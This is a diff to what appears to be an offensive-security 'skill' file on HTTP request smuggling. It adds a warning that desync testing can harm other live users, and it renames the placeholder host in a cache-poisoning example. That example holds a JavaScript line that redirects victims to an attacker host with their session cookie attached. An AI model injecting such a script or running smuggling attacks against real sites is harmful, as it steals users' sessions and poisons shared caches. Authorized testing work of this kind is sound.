@@ -17,6 +17,8 @@ These techniques are for authorized testing only. Before acting on any step agai
 
 # SKILL: HTTP Request Smuggling
 
+> **Desync attacks hit other live users.** A successful smuggle can capture someone else's request, hand them your response, or poison a shared cache. On live targets: start with timing-based detection, try CL.TE before TE.CL (a TE.CL probe can poison the socket for the next user), confirm only with requests on your own connections, use cache-busting parameters, never store or replay other users' requests, and stop at the first confirmation.
+
 ## Metadata
 - **Skill Name**: request-smuggling
 - **Folder**: offensive-request-smuggling
@@ -575,7 +577,7 @@ Content-Length: 100
 
 <script>
   // Malicious JavaScript injected into cached response
-  document.location='http://attacker.com/steal?cookie='+document.cookie;
+  document.location='http://attacker.example/steal?cookie='+document.cookie;
 </script>
 ```
 
